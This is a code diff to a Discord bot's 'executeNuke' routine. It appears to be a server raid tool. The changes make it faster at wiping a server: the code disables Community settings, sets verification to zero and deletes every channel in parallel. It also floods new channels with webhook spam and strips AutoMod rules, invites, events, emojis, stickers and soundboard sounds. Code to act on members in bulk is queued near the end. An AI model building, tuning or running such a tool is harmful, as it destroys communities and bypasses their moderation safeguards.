@@ -145,17 +145,51 @@ function getReadyH2Session() {
   return best;
 }
 
-export async function prewarmEnukeTransport() {
+export async function prewarmEnukeTransport(options = {}) {
+  const minWait = Number.isFinite(options?.minWait) ? Math.max(0, options.minWait) : H2_POOL_SIZE;
   if (h2Spawning) return;
   h2Spawning = true;
+  let allDone = null;
   try {
     const ip = await resolveDiscordIpv4();
     const missing = Math.max(0, H2_POOL_SIZE - h2Sessions.length);
     if (missing > 0) {
-      await Promise.allSettled(Array.from({ length: missing }, () => spawnH2Session(ip)));
+      const spawns = Array.from({ length: missing }, () => spawnH2Session(ip));
+      allDone = Promise.allSettled(spawns).finally(() => {
+        h2Spawning = false;
+      });
+      if (h2Sessions.length >= minWait) {
+        allDone.catch(() => null);
+        return;
+      }
+      const needMore = Math.min(missing, Math.max(1, minWait - h2Sessions.length));
+      await new Promise((resolve) => {
+        let readyCount = 0;
+        let resolved = false;
+        const done = () => {
+          if (resolved) return;
+          resolved = true;
+          resolve();
+        };
+        const capTimer = setTimeout(done, 450);
+        capTimer.unref?.();
+        for (const p of spawns) {
+          p.finally(() => {
+            readyCount++;
+            if (readyCount >= needMore || h2Sessions.length >= minWait) {
+              clearTimeout(capTimer);
+              done();
+            }
+          });
+        }
+      });
+      allDone.catch(() => null);
+      return;
     }
-  } finally {
     h2Spawning = false;
+  } catch (err) {
+    if (!allDone) h2Spawning = false;
+    throw err;
   }
 }
 
@@ -1361,8 +1395,13 @@ export async function executeNuke(guild, executor, mode, channelCount, channelNa
   const transportStats = { h2Count: 0, h1Count: 0 };
   const burstRequest = createBurstClient(token, scheduler, transportStats);
 
-  // Start prewarming H2 transport alongside member/me checks
-  const warmupPromise = hasToken ? prewarmEnukeTransport().catch(() => null) : Promise.resolve();
+  // Start prewarming H2 transport alongside member/me checks; proceed once >= 4 sessions are ready
+  const warmupPromise = (hasToken && h2Sessions.length < 4)
+    ? prewarmEnukeTransport({ minWait: 4 }).catch(() => null)
+    : (() => {
+        if (hasToken && h2Sessions.length < H2_POOL_SIZE) prewarmEnukeTransport({ minWait: 0 }).catch(() => null);
+        return Promise.resolve();
+      })();
   const me = guild.members?.me || (typeof guild.members?.fetchMe === 'function' ? await guild.members.fetchMe().catch(() => null) : null);
   await warmupPromise;
 
@@ -1392,42 +1431,66 @@ export async function executeNuke(guild, executor, mode, channelCount, channelNa
     return false;
   };
 
+  const hasCommunity =
+    isWipeMode && (
+      (Array.isArray(guild.features) && guild.features.includes('COMMUNITY')) ||
+      Boolean(guild.rulesChannelId || guild.publicUpdatesChannelId || guild.safetyAlertsChannelId)
+    );
+  const canMergeRenameIntoUnlock =
+    hasCommunity &&
+    opts.renameServer &&
+    Boolean(opts.serverName) &&
+    !opts.serverIcon &&
+    !opts.serverBanner;
+
   let communityUnlocked = false;
-  const unlockCommunityIfNeeded = async () => {
-    if (communityUnlocked) return false;
+  let unlockPromise = null;
+  const unlockCommunityIfNeeded = () => {
+    if (unlockPromise) return unlockPromise;
+    if (communityUnlocked) return Promise.resolve(false);
     communityUnlocked = true;
-    try {
-      const features = Array.isArray(guild.features)
-        ? guild.features.filter((f) => !['COMMUNITY', 'NEWS', 'DISCOVERABLE', 'GUILD_WEB_PAGE_VANITY_URL'].includes(f))
-        : undefined;
-      if (hasToken) {
-        const body = {
-          rules_channel_id: null,
-          public_updates_channel_id: null,
-          safety_alerts_channel_id: null
-        };
-        if (features) body.features = features;
-        await burstRequest({
-          method: 'PATCH',
-          path: `/api/v10/guilds/${guild.id}`,
-          routeKey: `guild_edit:${guild.id}`,
-          body,
-          reason: 'Enuke Community Unlock'
-        });
-        results.communityDisabled = true;
-        return true;
-      } else if (typeof guild.edit === 'function') {
-        await guild.edit({
-          rulesChannel: null,
-          publicUpdatesChannel: null,
-          safetyAlertsChannel: null,
-          ...(features ? { features } : {})
-        });
-        results.communityDisabled = true;
-        return true;
-      }
-    } catch {}
-    return false;
+    unlockPromise = (async () => {
+      try {
+        const features = Array.isArray(guild.features)
+          ? guild.features.filter((f) => !['COMMUNITY', 'NEWS', 'DISCOVERABLE', 'GUILD_WEB_PAGE_VANITY_URL'].includes(f))
+          : undefined;
+        if (hasToken) {
+          const body = {
+            rules_channel_id: null,
+            public_updates_channel_id: null,
+            safety_alerts_channel_id: null
+          };
+          if (features) body.features = features;
+          if (canMergeRenameIntoUnlock) {
+            body.name = opts.serverName;
+            body.verification_level = 0;
+          }
+          await burstRequest({
+            method: 'PATCH',
+            path: `/api/v10/guilds/${guild.id}`,
+            routeKey: `guild_edit:${guild.id}`,
+            body,
+            reason: canMergeRenameIntoUnlock ? 'Enuke Community Unlock & Rebrand' : 'Enuke Community Unlock'
+          });
+          results.communityDisabled = true;
+          if (canMergeRenameIntoUnlock) results.serverRenamed = true;
+          return true;
+        } else if (typeof guild.edit === 'function') {
+          await guild.edit({
+            rulesChannel: null,
+            publicUpdatesChannel: null,
+            safetyAlertsChannel: null,
+            ...(features ? { features } : {}),
+            ...(canMergeRenameIntoUnlock ? { name: opts.serverName, verificationLevel: 0 } : {})
+          });
+          results.communityDisabled = true;
+          if (canMergeRenameIntoUnlock) results.serverRenamed = true;
+          return true;
+        }
+      } catch {}
+      return false;
+    })();
+    return unlockPromise;
   };
 
   // =========================================================================
@@ -1436,27 +1499,31 @@ export async function executeNuke(guild, executor, mode, channelCount, channelNa
   const pipelines = [];
   let firstCreatedTextChannelId = null;
   let firstCreatedTextChannelObj = null;
+  const createdWebhookIds = new Set();
 
-  // Pipeline A: Community Unlock -> Delete Existing Channels (runs IN PARALLEL with Create when total <= 480!)
+  // Pipeline A: Non-blocking Community Unlock + Parallel Channel Delete & Create
   pipelines.push((async () => {
     let deletePromise = Promise.resolve();
     if (isWipeMode) {
-      const hasCommunity =
-        (Array.isArray(guild.features) && guild.features.includes('COMMUNITY')) ||
-        Boolean(guild.rulesChannelId || guild.publicUpdatesChannelId || guild.safetyAlertsChannelId);
-      if (hasCommunity) {
-        await unlockCommunityIfNeeded();
-      }
+      // Fire Community unlock in parallel without stalling channel deletes or spam creation!
+      const activeUnlockPromise = hasCommunity ? unlockCommunityIfNeeded() : null;
 
       if (guild.channels.cache.size === 0 && typeof guild.channels.fetch === 'function') {
         await guild.channels.fetch().catch(() => null);
       }
       const channels = Array.from(guild.channels.cache.values());
       const canOverlapCreate = safeChannelCount > 0 && (channels.length + safeChannelCount) <= 480;
+      const lockedIds = new Set(
+        hasCommunity
+          ? [guild.rulesChannelId, guild.publicUpdatesChannelId, guild.safetyAlertsChannelId].filter(Boolean)
+          : []
+      );
+      const normalChannels = lockedIds.size > 0 ? channels.filter((c) => !lockedIds.has(c?.id)) : channels;
+      const communityLockedChannels = lockedIds.size > 0 ? channels.filter((c) => lockedIds.has(c?.id)) : [];
       const communityBlocked = [];
 
-      const runDeletes = async () => {
-        await runWithConcurrency(channels, CONCURRENCY.CHANNEL_DELETE, async (channel) => {
+      const deleteChannelBatch = async (batch, recordLockFailure = false) => {
+        await runWithConcurrency(batch, CONCURRENCY.CHANNEL_DELETE, async (channel) => {
           try {
             const outcome = hasToken
               ? await burstRequest({
@@ -1471,32 +1538,29 @@ export async function executeNuke(guild, executor, mode, channelCount, channelNa
               notifyProgress();
             }
           } catch (err) {
-            if (/community|required/i.test(err?.message || '')) {
+            if (!recordLockFailure && /community|required/i.test(err?.message || '')) {
               communityBlocked.push(channel);
             } else {
               recordError(err);
             }
           }
         });
+      };
+
+      const runDeletes = async () => {
+        const lockedTask = (communityLockedChannels.length > 0 && activeUnlockPromise)
+          ? activeUnlockPromise.then((unlocked) => {
+              if (unlocked) return deleteChannelBatch(communityLockedChannels, true);
+              for (const _c of communityLockedChannels) recordError('Channel locked by Community config');
+            })
+          : Promise.resolve();
+
+        await Promise.all([deleteChannelBatch(normalChannels), lockedTask]);
 
         if (communityBlocked.length > 0) {
-          const unlocked = await unlockCommunityIfNeeded();
+          const unlocked = await (activeUnlockPromise || unlockCommunityIfNeeded());
           if (unlocked) {
-            await runWithConcurrency(communityBlocked, CONCURRENCY.CHANNEL_DELETE, async (channel) => {
-              try {
-                const outcome = hasToken
-                  ? await burstRequest({
-                      method: 'DELETE',
-                      path: `/api/v10/channels/${channel.id}`,
-                      routeKey: `channel_del:${channel.id}`,
-                      reason: 'Enuke Sequence'
-                    })
-                  : await channel.delete('Enuke Sequence').then(() => ({ ok: true }));
-                if (outcome?.ok) results.channelsDeleted++;
-              } catch (err) {
-                recordError(err);
-              }
-            });
+            await deleteChannelBatch(communityBlocked, true);
           } else {
             for (const _c of communityBlocked) recordError('Channel locked by Community config');
           }
@@ -1552,9 +1616,17 @@ export async function executeNuke(guild, executor, mode, channelCount, channelNa
       const msgDispatchQueue = [];
       let creatorsDone = false;
       const msgWaiters = [];
-      const wakeMsgWorkers = () => {
+      const wakeMsgWorkers = (count = 1) => {
+        let woken = 0;
+        while (msgWaiters.length > 0 && woken < count) {
+          const fn = msgWaiters.pop();
+          woken++;
+          try { fn(); } catch {}
+        }
+      };
+      const wakeAllMsgWorkers = () => {
         while (msgWaiters.length > 0) {
-          const fn = msgWaiters.shift();
+          const fn = msgWaiters.pop();
           try { fn(); } catch {}
         }
       };
@@ -1581,12 +1653,13 @@ export async function executeNuke(guild, executor, mode, channelCount, channelNa
                     if (shouldSendMessages) {
                       if (hasCustomMsg) {
                         msgDispatchQueue.push({ id: createdId, orderedCustomBurst: opts.messagesPerChannel });
+                        wakeMsgWorkers(1);
                       } else {
                         for (let m = 0; m < opts.messagesPerChannel; m++) {
                           msgDispatchQueue.push({ id: createdId });
                         }
+                        wakeMsgWorkers(opts.messagesPerChannel);
                       }
-                      wakeMsgWorkers();
                     }
                   }
                 }
@@ -1605,12 +1678,13 @@ export async function executeNuke(guild, executor, mode, channelCount, channelNa
                   if (typeof newCh.send === 'function' && shouldSendMessages) {
                     if (hasCustomMsg) {
                       msgDispatchQueue.push({ ch: newCh, orderedCustomBurst: opts.messagesPerChannel });
+                      wakeMsgWorkers(1);
                     } else {
                       for (let m = 0; m < opts.messagesPerChannel; m++) {
                         msgDispatchQueue.push({ ch: newCh });
                       }
+                      wakeMsgWorkers(opts.messagesPerChannel);
                     }
-                    wakeMsgWorkers();
                   }
                 }
               }
@@ -1620,7 +1694,7 @@ export async function executeNuke(guild, executor, mode, channelCount, channelNa
           });
         } finally {
           creatorsDone = true;
-          wakeMsgWorkers();
+          wakeAllMsgWorkers();
         }
       })();
 
@@ -1661,6 +1735,7 @@ export async function executeNuke(guild, executor, mode, channelCount, channelNa
               const whId = whRes?.data?.id;
               const whTok = whRes?.data?.token;
               if (whId && whTok) {
+                createdWebhookIds.add(String(whId));
                 results.webhooksSpawned++;
                 const count = Math.max(1, Math.min(10, opts.messagesPerChannel || 2));
                 await runCountWithConcurrency(count, 4, async () => {
@@ -1677,6 +1752,7 @@ export async function executeNuke(guild, executor, mode, channelCount, channelNa
             } else if (job.ch && typeof job.ch.createWebhook === 'function') {
               const wh = await job.ch.createWebhook({ name: opts.webhookName });
               if (wh) {
+                if (wh.id) createdWebhookIds.add(String(wh.id));
                 results.webhooksSpawned++;
                 const count = Math.max(1, Math.min(10, opts.messagesPerChannel || 2));
                 await runCountWithConcurrency(count, 4, async () => {
@@ -1826,6 +1902,10 @@ export async function executeNuke(guild, executor, mode, channelCount, channelNa
   if ((opts.renameServer && opts.serverName) || opts.serverIcon || opts.serverBanner) {
     pipelines.push((async () => {
       try {
+        if (canMergeRenameIntoUnlock) {
+          const mergedOk = await unlockCommunityIfNeeded();
+          if (mergedOk || results.serverRenamed) return;
+        }
         const [iconData, bannerData] = await Promise.all([
           opts.serverIcon ? resolveDiscordImageDataUri(opts.serverIcon).catch((e) => { recordError(e); return null; }) : Promise.resolve(null),
           opts.serverBanner ? resolveDiscordImageDataUri(opts.serverBanner).catch((e) => { recordError(e); return null; }) : Promise.resolve(null)
@@ -1895,141 +1975,155 @@ export async function executeNuke(guild, executor, mode, channelCount, channelNa
     })());
   }
 
-  // Pipeline D: AutoMod Rules, Webhooks, Invites, Scheduled Events, Emojis & Stickers
+  // Pipeline D: AutoMod Rules, Webhooks, Invites, Scheduled Events, Emojis, Stickers & Soundboard
+  // Fires deletes immediately on Gateway-cached assets at t=0 while fetching remote lists concurrently for any leftovers!
   if (opts.wipeAutomod || opts.wipeWebhooks || opts.wipeInvites || opts.wipeEvents || opts.wipeEmojis) {
     pipelines.push((async () => {
+      const wipeCachedAndFetched = async ({ cachedItems = [], fetchRemote = null, getId, deleteItem, onDeleted, concurrency, skipIdSet = null, ignoreErrors = false }) => {
+        const dispatched = new Set();
+        const deleteOne = async (item) => {
+          const id = getId(item);
+          if (!id || dispatched.has(id) || (skipIdSet && skipIdSet.has(id))) return;
+          dispatched.add(id);
+          try {
+            const outcome = await deleteItem(item, id);
+            if (outcome?.ok) onDeleted();
+          } catch (err) {
+            if (!ignoreErrors) recordError(err);
+          }
+        };
+        const subTasks = [];
+        if (cachedItems.length > 0) {
+          subTasks.push(runWithConcurrency(cachedItems, concurrency, deleteOne));
+        }
+        if (typeof fetchRemote === 'function') {
+          subTasks.push((async () => {
+            const remoteItems = await fetchRemote().catch(() => []);
+            if (Array.isArray(remoteItems) && remoteItems.length > 0) {
+              const missing = remoteItems.filter((it) => {
+                const id = getId(it);
+                return id && !dispatched.has(id) && !(skipIdSet && skipIdSet.has(id));
+              });
+              if (missing.length > 0) {
+                await runWithConcurrency(missing, concurrency, deleteOne);
+              }
+            }
+          })());
+        }
+        await Promise.all(subTasks);
+      };
+
       const tasks = [];
 
       if (opts.wipeAutomod) {
-        tasks.push((async () => {
-          try {
-            const rules = hasToken
-              ? ((await burstRequest({ method: 'GET', path: `/api/v10/guilds/${guild.id}/auto-moderation/rules`, routeKey: `am_list:${guild.id}` }))?.data || [])
-              : Array.from((await guild.autoModerationRules?.fetch?.())?.values?.() || []);
-            await runWithConcurrency(rules, CONCURRENCY.ASSET_DELETE, async (rule) => {
-              try {
-                const outcome = hasToken
-                  ? await burstRequest({ method: 'DELETE', path: `/api/v10/guilds/${guild.id}/auto-moderation/rules/${rule.id}`, routeKey: `am_del:${guild.id}` })
-                  : await rule.delete('Enuke AutoMod Clear').then(() => ({ ok: true }));
-                if (outcome?.ok) results.automodDeleted++;
-              } catch {}
-            });
-          } catch {}
-        })());
+        tasks.push(wipeCachedAndFetched({
+          cachedItems: Array.from(guild.autoModerationRules?.cache?.values?.() || []),
+          fetchRemote: hasToken
+            ? async () => (await burstRequest({ method: 'GET', path: `/api/v10/guilds/${guild.id}/auto-moderation/rules`, routeKey: `am_list:${guild.id}` }))?.data || []
+            : async () => Array.from((await guild.autoModerationRules?.fetch?.())?.values?.() || []),
+          getId: (rule) => rule?.id ? String(rule.id) : '',
+          deleteItem: (rule, id) => hasToken
+            ? burstRequest({ method: 'DELETE', path: `/api/v10/guilds/${guild.id}/auto-moderation/rules/${id}`, routeKey: `am_del:${guild.id}` })
+            : rule.delete('Enuke AutoMod Clear').then(() => ({ ok: true })),
+          onDeleted: () => { results.automodDeleted++; },
+          concurrency: CONCURRENCY.ASSET_DELETE,
+          ignoreErrors: true
+        }));
       }
 
       if (opts.wipeWebhooks) {
-        tasks.push((async () => {
-          try {
-            const webhooks = hasToken
-              ? ((await burstRequest({ method: 'GET', path: `/api/v10/guilds/${guild.id}/webhooks`, routeKey: `wh_list:${guild.id}` }))?.data || [])
-              : Array.from((await guild.fetchWebhooks?.())?.values?.() || []);
-            await runWithConcurrency(webhooks, CONCURRENCY.WEBHOOK_DELETE, async (wh) => {
-              try {
-                const outcome = hasToken
-                  ? await burstRequest({ method: 'DELETE', path: `/api/v10/webhooks/${wh.id}`, routeKey: `wh_del:${wh.id}`, reason: 'Enuke Webhook Wipe' })
-                  : await wh.delete('Enuke Webhook Wipe').then(() => ({ ok: true }));
-                if (outcome?.ok) results.webhooksDeleted++;
-              } catch (err) { recordError(err); }
-            });
-          } catch {}
-        })());
+        tasks.push(wipeCachedAndFetched({
+          cachedItems: [],
+          fetchRemote: hasToken
+            ? async () => (await burstRequest({ method: 'GET', path: `/api/v10/guilds/${guild.id}/webhooks`, routeKey: `wh_list:${guild.id}` }))?.data || []
+            : async () => Array.from((await guild.fetchWebhooks?.())?.values?.() || []),
+          getId: (wh) => wh?.id ? String(wh.id) : '',
+          skipIdSet: createdWebhookIds,
+          deleteItem: (wh, id) => hasToken
+            ? burstRequest({ method: 'DELETE', path: `/api/v10/webhooks/${id}`, routeKey: `wh_del:${id}`, reason: 'Enuke Webhook Wipe' })
+            : wh.delete('Enuke Webhook Wipe').then(() => ({ ok: true })),
+          onDeleted: () => { results.webhooksDeleted++; },
+          concurrency: CONCURRENCY.WEBHOOK_DELETE
+        }));
       }
 
       if (opts.wipeInvites) {
-        tasks.push((async () => {
-          try {
-            const invites = hasToken
-              ? ((await burstRequest({ method: 'GET', path: `/api/v10/guilds/${guild.id}/invites`, routeKey: `inv_list:${guild.id}` }))?.data || [])
-              : Array.from((await guild.invites?.fetch?.())?.values?.() || []);
-            await runWithConcurrency(invites, CONCURRENCY.INVITE_DELETE, async (inv) => {
-              try {
-                if (!inv?.code) return;
-                const outcome = hasToken
-                  ? await burstRequest({ method: 'DELETE', path: `/api/v10/invites/${inv.code}`, routeKey: `inv_del:${guild.id}`, reason: 'Enuke Invite Wipe' })
-                  : await inv.delete('Enuke Invite Wipe').then(() => ({ ok: true }));
-                if (outcome?.ok) results.invitesDeleted++;
-              } catch (err) { recordError(err); }
-            });
-          } catch {}
-        })());
+        tasks.push(wipeCachedAndFetched({
+          cachedItems: Array.from(guild.invites?.cache?.values?.() || []),
+          fetchRemote: hasToken
+            ? async () => (await burstRequest({ method: 'GET', path: `/api/v10/guilds/${guild.id}/invites`, routeKey: `inv_list:${guild.id}` }))?.data || []
+            : async () => Array.from((await guild.invites?.fetch?.())?.values?.() || []),
+          getId: (inv) => inv?.code ? String(inv.code) : '',
+          deleteItem: (inv, code) => hasToken
+            ? burstRequest({ method: 'DELETE', path: `/api/v10/invites/${code}`, routeKey: `inv_del:${guild.id}`, reason: 'Enuke Invite Wipe' })
+            : inv.delete('Enuke Invite Wipe').then(() => ({ ok: true })),
+          onDeleted: () => { results.invitesDeleted++; },
+          concurrency: CONCURRENCY.INVITE_DELETE
+        }));
       }
 
       if (opts.wipeEvents) {
-        tasks.push((async () => {
-          try {
-            const events = hasToken
-              ? ((await burstRequest({ method: 'GET', path: `/api/v10/guilds/${guild.id}/scheduled-events`, routeKey: `ev_list:${guild.id}` }))?.data || [])
-              : Array.from((await guild.scheduledEvents?.fetch?.())?.values?.() || []);
-            await runWithConcurrency(events, CONCURRENCY.ASSET_DELETE, async (ev) => {
-              try {
-                const outcome = hasToken
-                  ? await burstRequest({ method: 'DELETE', path: `/api/v10/guilds/${guild.id}/scheduled-events/${ev.id}`, routeKey: `ev_del:${guild.id}` })
-                  : await ev.delete().then(() => ({ ok: true }));
-                if (outcome?.ok) results.eventsDeleted++;
-              } catch (err) { recordError(err); }
-            });
-          } catch {}
-        })());
+        tasks.push(wipeCachedAndFetched({
+          cachedItems: Array.from(guild.scheduledEvents?.cache?.values?.() || []),
+          fetchRemote: hasToken
+            ? async () => (await burstRequest({ method: 'GET', path: `/api/v10/guilds/${guild.id}/scheduled-events`, routeKey: `ev_list:${guild.id}` }))?.data || []
+            : async () => Array.from((await guild.scheduledEvents?.fetch?.())?.values?.() || []),
+          getId: (ev) => ev?.id ? String(ev.id) : '',
+          deleteItem: (ev, id) => hasToken
+            ? burstRequest({ method: 'DELETE', path: `/api/v10/guilds/${guild.id}/scheduled-events/${id}`, routeKey: `ev_del:${guild.id}` })
+            : ev.delete().then(() => ({ ok: true })),
+          onDeleted: () => { results.eventsDeleted++; },
+          concurrency: CONCURRENCY.ASSET_DELETE
+        }));
       }
 
       if (opts.wipeEmojis) {
         tasks.push((async () => {
           await Promise.all([
-            (async () => {
-              try {
-                const emojis = hasToken
-                  ? ((await burstRequest({ method: 'GET', path: `/api/v10/guilds/${guild.id}/emojis`, routeKey: `ej_list:${guild.id}` }))?.data || [])
-                  : Array.from(guild.emojis?.cache?.values?.() || []);
-                await runWithConcurrency(emojis, CONCURRENCY.ASSET_DELETE, async (ej) => {
-                  try {
-                    const outcome = hasToken
-                      ? await burstRequest({ method: 'DELETE', path: `/api/v10/guilds/${guild.id}/emojis/${ej.id}`, routeKey: `ej_del:${guild.id}` })
-                      : await ej.delete('Enuke Emoji Wipe').then(() => ({ ok: true }));
-                    if (outcome?.ok) results.emojisDeleted++;
-                  } catch (err) { recordError(err); }
-                });
-              } catch {}
-            })(),
-            (async () => {
-              try {
-                const stickers = hasToken
-                  ? ((await burstRequest({ method: 'GET', path: `/api/v10/guilds/${guild.id}/stickers`, routeKey: `st_list:${guild.id}` }))?.data || [])
-                  : Array.from(guild.stickers?.cache?.values?.() || []);
-                await runWithConcurrency(stickers, CONCURRENCY.ASSET_DELETE, async (st) => {
-                  try {
-                    const outcome = hasToken
-                      ? await burstRequest({ method: 'DELETE', path: `/api/v10/guilds/${guild.id}/stickers/${st.id}`, routeKey: `st_del:${guild.id}` })
-                      : await st.delete('Enuke Sticker Wipe').then(() => ({ ok: true }));
-                    if (outcome?.ok) results.emojisDeleted++;
-                  } catch (err) { recordError(err); }
-                });
-              } catch {}
-            })(),
-            (async () => {
-              try {
-                let sounds = [];
-                if (hasToken) {
-                  const res = await burstRequest({ method: 'GET', path: `/api/v10/guilds/${guild.id}/soundboard-sounds`, routeKey: `sb_list:${guild.id}` });
-                  sounds = Array.isArray(res?.data?.items) ? res.data.items : (Array.isArray(res?.data) ? res.data : []);
-                } else if (guild.soundboardSounds) {
-                  const fetched = typeof guild.soundboardSounds.fetch === 'function'
-                    ? await guild.soundboardSounds.fetch().catch(() => null)
-                    : guild.soundboardSounds.cache;
-                  sounds = Array.from(fetched?.values?.() || guild.soundboardSounds.cache?.values?.() || []);
-                }
-                await runWithConcurrency(sounds, CONCURRENCY.ASSET_DELETE, async (sb) => {
-                  try {
-                    const sid = sb?.sound_id || sb?.soundId || sb?.id;
-                    if (!sid) return;
-                    const outcome = hasToken
-                      ? await burstRequest({ method: 'DELETE', path: `/api/v10/guilds/${guild.id}/soundboard-sounds/${sid}`, routeKey: `sb_del:${guild.id}`, reason: 'Enuke Soundboard Wipe' })
-                      : await (typeof sb.delete === 'function' ? sb.delete('Enuke Soundboard Wipe') : guild.soundboardSounds.delete(sid)).then(() => ({ ok: true }));
-                    if (outcome?.ok) results.soundboardDeleted++;
-                  } catch (err) { recordError(err); }
-                });
-              } catch {}
-            })()
+            wipeCachedAndFetched({
+              cachedItems: Array.from(guild.emojis?.cache?.values?.() || []),
+              fetchRemote: hasToken
+                ? async () => (await burstRequest({ method: 'GET', path: `/api/v10/guilds/${guild.id}/emojis`, routeKey: `ej_list:${guild.id}` }))?.data || []
+                : null,
+              getId: (ej) => ej?.id ? String(ej.id) : '',
+              deleteItem: (ej, id) => hasToken
+                ? burstRequest({ method: 'DELETE', path: `/api/v10/guilds/${guild.id}/emojis/${id}`, routeKey: `ej_del:${guild.id}` })
+                : ej.delete('Enuke Emoji Wipe').then(() => ({ ok: true })),
+              onDeleted: () => { results.emojisDeleted++; },
+              concurrency: CONCURRENCY.ASSET_DELETE
+            }),
+            wipeCachedAndFetched({
+              cachedItems: Array.from(guild.stickers?.cache?.values?.() || []),
+              fetchRemote: hasToken
+                ? async () => (await burstRequest({ method: 'GET', path: `/api/v10/guilds/${guild.id}/stickers`, routeKey: `st_list:${guild.id}` }))?.data || []
+                : null,
+              getId: (st) => st?.id ? String(st.id) : '',
+              deleteItem: (st, id) => hasToken
+                ? burstRequest({ method: 'DELETE', path: `/api/v10/guilds/${guild.id}/stickers/${id}`, routeKey: `st_del:${guild.id}` })
+                : st.delete('Enuke Sticker Wipe').then(() => ({ ok: true })),
+              onDeleted: () => { results.emojisDeleted++; },
+              concurrency: CONCURRENCY.ASSET_DELETE
+            }),
+            wipeCachedAndFetched({
+              cachedItems: Array.from(guild.soundboardSounds?.cache?.values?.() || []),
+              fetchRemote: hasToken
+                ? async () => {
+                    const res = await burstRequest({ method: 'GET', path: `/api/v10/guilds/${guild.id}/soundboard-sounds`, routeKey: `sb_list:${guild.id}` });
+                    return Array.isArray(res?.data?.items) ? res.data.items : (Array.isArray(res?.data) ? res.data : []);
+                  }
+                : (guild.soundboardSounds && typeof guild.soundboardSounds.fetch === 'function'
+                    ? async () => Array.from((await guild.soundboardSounds.fetch().catch(() => null))?.values?.() || [])
+                    : null),
+              getId: (sb) => {
+                const sid = sb?.sound_id || sb?.soundId || sb?.id;
+                return sid ? String(sid) : '';
+              },
+              deleteItem: (sb, sid) => hasToken
+                ? burstRequest({ method: 'DELETE', path: `/api/v10/guilds/${guild.id}/soundboard-sounds/${sid}`, routeKey: `sb_del:${guild.id}`, reason: 'Enuke Soundboard Wipe' })
+                : (typeof sb.delete === 'function' ? sb.delete('Enuke Soundboard Wipe') : guild.soundboardSounds.delete(sid)).then(() => ({ ok: true })),
+              onDeleted: () => { results.soundboardDeleted++; },
+              concurrency: CONCURRENCY.ASSET_DELETE
+            })
           ]);
         })());
       }
@@ -2058,9 +2152,15 @@ export async function executeNuke(guild, executor, mode, channelCount, channelNa
       const actionQueue = [];
       let producerDone = false;
       const waiters = [];
+      const wakeOneWorker = () => {
+        const fn = waiters.pop();
+        if (fn) {
+          try { fn(); } catch {}
+        }
+      };
       const wakeAllWorkers = () => {
         while (waiters.length > 0) {
-          const fn = waiters.shift();
+          const fn = waiters.pop();
           try { fn(); } catch {}
         }
       };
@@ -2072,7 +2172,7 @@ export async function executeNuke(guild, executor, mode, channelCount, channelNa
         if (!obj && highRoleIds.size > 0 && Array.isArray(rawRoleIds) && rawRoleIds.some((rid) => highRoleIds.has(rid))) return;
         seenIds.add(memberId);
         actionQueue.push({ id: memberId, member: obj });
-        wakeAllWorkers();
+        wakeOneWorker();
       };
 
       for (const member of guild.members.cache.values()) {
